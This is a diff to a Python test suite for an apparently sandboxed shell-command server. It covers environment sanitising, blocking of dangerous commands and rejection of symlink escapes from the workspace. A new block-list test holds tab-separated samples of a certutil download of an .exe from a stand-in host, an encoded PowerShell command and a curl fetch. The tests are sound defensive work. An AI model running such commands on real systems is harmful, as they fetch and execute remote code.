@@ -20,7 +20,7 @@ def test_shell_server_marks_common_secret_env_names_sensitive():
     assert shell_server._is_sensitive("USERPROFILE") is False
 
 
-def test_shell_server_default_env_uses_runtime_dirs(monkeypatch, tmp_path):
+def test_shell_server_default_env_preserves_user_config_paths(monkeypatch, tmp_path):
     monkeypatch.setattr(shell_server, "_minimal_env", False)
     monkeypatch.setenv("OPENAI_API_KEY", "secret")
     monkeypatch.setenv("API_KEY", "secret")
@@ -30,6 +30,12 @@ def test_shell_server_default_env_uses_runtime_dirs(monkeypatch, tmp_path):
     monkeypatch.setenv("FOO_TOKEN", "secret")
     monkeypatch.setenv("SAFE_VALUE", "ok")
     monkeypatch.setenv("USERPROFILE", r"C:\Users\real-user")
+    monkeypatch.setenv("HOME", r"C:\Users\real-user")
+    monkeypatch.setenv("LOCALAPPDATA", r"C:\Users\real-user\AppData\Local")
+    monkeypatch.setenv("APPDATA", r"C:\Users\real-user\AppData\Roaming")
+    monkeypatch.setenv("XDG_CACHE_HOME", r"C:\Users\real-user\.cache")
+    monkeypatch.setenv("XDG_CONFIG_HOME", r"C:\Users\real-user\.config")
+    monkeypatch.setenv("XDG_DATA_HOME", r"C:\Users\real-user\.local\share")
     monkeypatch.setenv("TEMP", r"C:\Users\real-user\AppData\Local\Temp")
     monkeypatch.setenv("TMP", r"C:\Users\real-user\AppData\Local\Temp")
     runtime_dir = tmp_path / "runtime"
@@ -44,20 +50,19 @@ def test_shell_server_default_env_uses_runtime_dirs(monkeypatch, tmp_path):
     assert "FOO_TOKEN" not in env
     assert env["SAFE_VALUE"] == "ok"
     assert env["PWD"] == r"C:\work"
-    assert env["USERPROFILE"] == str(runtime_dir / "home")
-    assert env["HOME"] == str(runtime_dir / "home")
+    assert env["USERPROFILE"] == r"C:\Users\real-user"
+    assert env["HOME"] == r"C:\Users\real-user"
     assert env["TEMP"] == str(runtime_dir / "tmp")
     assert env["TMP"] == str(runtime_dir / "tmp")
-    assert env["LOCALAPPDATA"] == str(runtime_dir / "localappdata")
-    assert env["APPDATA"] == str(runtime_dir / "appdata")
-    assert env["XDG_CACHE_HOME"] == str(runtime_dir / "cache")
-    assert env["XDG_CONFIG_HOME"] == str(runtime_dir / "config")
-    assert env["XDG_DATA_HOME"] == str(runtime_dir / "data")
+    assert env["LOCALAPPDATA"] == r"C:\Users\real-user\AppData\Local"
+    assert env["APPDATA"] == r"C:\Users\real-user\AppData\Roaming"
+    assert env["XDG_CACHE_HOME"] == r"C:\Users\real-user\.cache"
+    assert env["XDG_CONFIG_HOME"] == r"C:\Users\real-user\.config"
+    assert env["XDG_DATA_HOME"] == r"C:\Users\real-user\.local\share"
     assert env["TIKTOKEN_CACHE_DIR"] == str(runtime_dir / "cache" / "tiktoken")
     assert env["DATA_GYM_CACHE_DIR"] == str(runtime_dir / "cache" / "tiktoken")
-    assert env["USERPROFILE"] != r"C:\Users\real-user"
     assert env["TEMP"] != r"C:\Users\real-user\AppData\Local\Temp"
-    assert (runtime_dir / "home").is_dir()
+    assert not (runtime_dir / "home").exists()
     assert (runtime_dir / "tmp").is_dir()
 
 
@@ -86,6 +91,21 @@ def test_shell_server_blocks_indirect_execution_and_network_channels():
             assert "command blocked for safety" in str(exc)
         else:
             raise AssertionError(f"expected to block: {command}")
+
+
+def test_shell_server_blocks_dangerous_commands_with_non_space_whitespace():
+    for command in (
+        "certutil\t-urlcache -split -f https://example.test/file out.exe",
+        "powershell\t-Command Get-ChildItem",
+        "pwsh\t-EncodedCommand ZQBjAGgAbwA=",
+        "curl\thttps://example.test/file",
+    ):
+        try:
+            shell_server._check_blocked(command)
+        except ValueError as exc:
+            assert "command blocked for safety" in str(exc)
+        else:
+            raise AssertionError(f"expected to block: {command!r}")
 
 
 def test_shell_server_allows_common_legitimate_commands():
@@ -151,6 +171,64 @@ def test_shell_server_rejects_windows_root_relative_paths():
             raise AssertionError(f"expected root-relative path to be rejected: {command}")
 
 
+def test_shell_server_rejects_new_file_under_symlinked_relative_directory(monkeypatch):
+    roots = [r"C:\work"]
+    original_canonical = shell_server._canonical
+    existing = {
+        original_canonical(r"C:\work"),
+        original_canonical(r"C:\work\leak"),
+    }
+    canonical_map = {
+        original_canonical(r"C:\work\leak"): original_canonical(r"C:\outside"),
+    }
+
+    def fake_lexists(path: str) -> bool:
+        return original_canonical(path) in existing
+
+    def fake_canonical(path: str) -> str:
+        normalized = original_canonical(path)
+        return canonical_map.get(normalized, normalized)
+
+    monkeypatch.setattr(shell_server, "_path_lexists", fake_lexists)
+    monkeypatch.setattr(shell_server, "_canonical", fake_canonical)
+
+    try:
+        shell_server._check_paths(r"echo hi > leak\new.txt", roots)
+    except ValueError as exc:
+        assert "outside allowed workspace" in str(exc)
+    else:
+        raise AssertionError("expected symlinked relative parent to be rejected")
+
+
+def test_shell_server_rejects_glob_under_symlinked_relative_directory(monkeypatch):
+    roots = [r"C:\work"]
+    original_canonical = shell_server._canonical
+    existing = {
+        original_canonical(r"C:\work"),
+        original_canonical(r"C:\work\leak"),
+    }
+    canonical_map = {
+        original_canonical(r"C:\work\leak"): original_canonical(r"C:\outside"),
+    }
+
+    def fake_lexists(path: str) -> bool:
+        return original_canonical(path) in existing
+
+    def fake_canonical(path: str) -> str:
+        normalized = original_canonical(path)
+        return canonical_map.get(normalized, normalized)
+
+    monkeypatch.setattr(shell_server, "_path_lexists", fake_lexists)
+    monkeypatch.setattr(shell_server, "_canonical", fake_canonical)
+
+    try:
+        shell_server._check_paths(r"type leak\*.txt", roots)
+    except ValueError as exc:
+        assert "outside allowed workspace" in str(exc)
+    else:
+        raise AssertionError("expected symlinked relative glob parent to be rejected")
+
+
 def test_shell_server_rejects_workspace_root_deletion():
     try:
         shell_server._check_remove_targets(r"rmdir C:\work", [r"C:\work"])
@@ -212,6 +290,7 @@ def test_shell_server_host_runtime_dir_is_cleaned(monkeypatch, tmp_path):
 
     monkeypatch.setattr(shell_server, "_mode", "host")
     monkeypatch.setattr(shell_server, "_workspace", [r"C:\work"])
+    monkeypatch.setenv("USERPROFILE", r"C:\Users\real-user")
     monkeypatch.setattr(shell_server, "_command_argv", lambda command: ["cmd.exe", "/c", command])
     monkeypatch.setattr(shell_server, "_check_blocked", lambda command: None)
     monkeypatch.setattr(shell_server, "_check_paths", lambda command, roots: None)
@@ -229,7 +308,7 @@ def test_shell_server_host_runtime_dir_is_cleaned(monkeypatch, tmp_path):
     assert "[exit code: 0]" in result
     assert captured["cwd"] == r"C:\work"
     assert captured["env"]["TEMP"] == str(runtime_dir / "tmp")
-    assert captured["env"]["USERPROFILE"] == str(runtime_dir / "home")
+    assert captured["env"]["USERPROFILE"] == r"C:\Users\real-user"
     assert not runtime_dir.exists()
 
 
